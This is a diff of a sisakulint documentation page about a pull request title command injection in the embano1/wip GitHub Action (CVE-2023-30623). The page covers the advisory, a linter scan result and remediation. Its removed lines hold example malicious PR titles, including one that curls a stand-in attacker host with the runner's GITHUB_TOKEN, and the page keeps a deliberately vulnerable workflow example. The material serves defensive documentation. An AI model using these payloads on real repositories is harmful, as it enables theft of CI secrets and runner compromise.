@@ -1,50 +1,37 @@
 ---
-title: "GHSA-rg3q-prf8-qxmp"
+title: "WIP Action: pull request title injection"
 weight: 34
 ---
 
-# GHSA-rg3q-prf8-qxmp
+# GHSA-rg3q-prf8-qxmp: WIP Action: pull request title injection
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
+The wip action inserted a pull request title into a run script. A crafted title could be interpreted as shell code within the action, even when the calling workflow contained no direct title interpolation.
+
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-rg3q-prf8-qxmp) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
+
+| Field | Advisory record |
+|---|---|
 | CVE | CVE-2023-30623 |
-| Affected Action | embano1/wip |
-| Severity | High (CVSS 8.8) |
-| Vulnerability Type | Command Injection (CWE-77) |
-| Published | 2025-01-29 |
+| Advisory severity | high |
+| Database publication | 2023-04-24 |
 
-## Vulnerability Description
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `embano1/wip` | `< 2` | `2` |
 
-The embano1/wip GitHub Action (versions < 2) contains a command injection vulnerability where the `github.event.pull_request.title` parameter is used in a run statement through string interpolation. This creates an insecure execution path where malicious PR titles can execute arbitrary code on GitHub runners.
+## How the vulnerability works
 
-**Technical Details:**
-- CVSS Score: 8.8/10 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H)
-- CWE-77: Improper Neutralization of Special Elements used in a Command (Command Injection)
-- EPSS: 1.352% (80th percentile)
-- Attack Vector: Network-based with low attack complexity
-- Privileges Required: Low (requires ability to create pull requests)
+A pull request title is controlled by its author and can change independently of the repository files. The affected action used that title in a generated shell program. A caller does not need to check out contributor code for this input channel to exist.
 
-**Attack Vector:**
-Any GitHub user can trigger this vulnerability by creating a pull request with a malicious commit message. Note that first-time PR requests require approval, but attackers can:
-1. Submit a legitimate PR first to gain approval
-2. Then exploit the vulnerability with a malicious PR title
+Upgrade the action and inspect any other title-processing automation. Prefix checks such as recognizing a work-in-progress marker do not turn the remainder of the title into trusted shell text. Read it as data, apply the intended title test, and keep notification or status-update credentials scoped to that operation.
 
-**Impact:**
-- Execute arbitrary code on GitHub runners (crypto-mining, resource waste)
-- Exfiltrate CI/CD secrets including repository tokens
-- Compromise pipeline integrity
+## Documentation example
 
-**The Fix (v2):**
-The security patch implements proper input handling:
-- Before: `if [[ '${{ inputs.title }}' =~ ${{ inputs.regex }} ]]; then`
-- After: Uses environment variables `env: TITLE: ${{ inputs.title }}` and `REGEX: ${{ inputs.regex }}`
-- Added input validation checks to ensure TITLE and REGEX are set
-- Improved error handling with validation checks
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request:
@@ -74,81 +61,42 @@ jobs:
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker creates a PR with title:
-- `WIP: Fix bug $(curl http://attacker.com/?token=$GITHUB_TOKEN)`
-- `[WIP] Feature $(printenv >> $GITHUB_STEP_SUMMARY)`
-- The injected commands execute during WIP status check
+## Reproduced result with v0.4.2
 
-## sisakulint Detection Result
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-```
-script/actions/advisory/GHSA-rg3q-prf8-qxmp-vulnerable.yaml:26:24: code injection (medium): "github.event.pull_request.title" is potentially untrusted. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectionmedium/ [code-injection-medium]
-script/actions/advisory/GHSA-rg3q-prf8-qxmp-vulnerable.yaml:40:37: code injection (medium): "github.event.pull_request.title" is potentially untrusted. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectionmedium/ [code-injection-medium]
-script/actions/advisory/GHSA-rg3q-prf8-qxmp-vulnerable.yaml:40:37: argument injection (medium): "github.event.pull_request.title" is potentially untrusted and used as command-line argument to 'gh'. Attackers can inject malicious options (e.g., --output=/etc/passwd). Use '--' to end option parsing or pass through environment variables. See https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions [argument-injection-medium]
-script/actions/advisory/GHSA-rg3q-prf8-qxmp-vulnerable.yaml:47:33: code injection (medium): "github.event.pull_request.title" is potentially untrusted. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectionmedium/ [code-injection-medium]
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Analysis
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [permissions]({{< ref "docs/rules/permissions.md" >}}) · `unwritten` | conditional | high | 7:5 |
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | CodeInjectionMediumRule | Yes |
-| Yes | ArgumentInjectionMediumRule | Yes |
+Exit code: **2**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-sisakulint successfully detects the command injection vulnerabilities in PR title handling at lines 26, 40, and 47. It also detects the argument injection vulnerability at line 40 where the untrusted PR title is passed to the `gh` command, which could allow option injection attacks.
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-## Mitigation
+- `{"eq":true,"query":{"kind":"repo.default-token-write"}}`
 
-1. **Use environment variables**: Primary and most effective mitigation
-   ```yaml
-   env:
-     PR_TITLE: ${{ github.event.pull_request.title }}
-   run: |
-     echo "Checking PR title"
+## Relationship to the advisory
 
-     if echo "$PR_TITLE" | grep -i "wip"; then
-       echo "This is a WIP PR"
-       exit 1
-     fi
-   ```
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
 
-2. **Safe label update**: Use environment variables for all GitHub CLI operations
-   ```yaml
-   env:
-     PR_NUMBER: ${{ github.event.pull_request.number }}
-     PR_TITLE: ${{ github.event.pull_request.title }}
-     GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
-   run: |
-     if [[ "$PR_TITLE" =~ ^[a-zA-Z0-9\ \:\-\_]+$ ]]; then
-       gh pr edit "$PR_NUMBER" --add-label "status: reviewed"
-     fi
-   ```
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-3. **Input validation**: Validate PR title format
-   ```yaml
-   env:
-     PR_TITLE: ${{ github.event.pull_request.title }}
-   run: |
-     # Validate title contains only safe characters
-     if [[ ! "$PR_TITLE" =~ [\$\`\(] ]]; then
-       echo "Valid title"
-     else
-       echo "Suspicious characters in title"
-       exit 1
-     fi
-   ```
+## Remediation
 
-4. **Use GitHub Actions expressions**: Check WIP status using GitHub expressions
-   ```yaml
-   if: startsWith(github.event.pull_request.title, 'WIP:') || startsWith(github.event.pull_request.title, '[WIP]')
-   ```
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
 
-## References
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
 
-- [GitHub Advisory](https://github.com/advisories/GHSA-rg3q-prf8-qxmp)
-- [Repository Security Advisory](https://github.com/embano1/wip/security/advisories/GHSA-rg3q-prf8-qxmp)
-- [Security Patch Commit](https://github.com/embano1/wip/commit/c25450f77ed02c20d00b76ee3b33ff43838739a2)
-- [embano1/wip Repository](https://github.com/embano1/wip)
-- [sisakulint: Code Injection Rules]({{< ref "../rules/codeinjectioncritical.md" >}})
-- [sisakulint: Argument Injection Rules]({{< ref "../rules/argumentinjection.md" >}})
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-rg3q-prf8-qxmp)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
